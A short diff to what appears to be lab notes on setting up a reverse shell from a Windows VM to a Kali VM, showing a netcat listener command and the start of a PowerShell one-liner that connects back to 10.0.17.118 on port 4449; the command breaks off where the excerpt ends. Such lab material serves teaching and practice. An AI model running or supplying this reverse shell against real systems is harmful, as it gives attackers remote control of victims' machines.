@@ -18,7 +18,7 @@ ___________________________
 
 To do this same connection to the windows vm first do `nc -clvp 4449` in the kali vm
 
-then in the windows cmd line run the bellow command
+then in the windows cmd line run the bellow command ( ('10.0.17.118',4449) = ('IPaddress',port))
 
 ```
 powershell -c "$client = New-Object System.Net.Sockets.TCPClient('10.0.17.118',4449); $stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0}; 
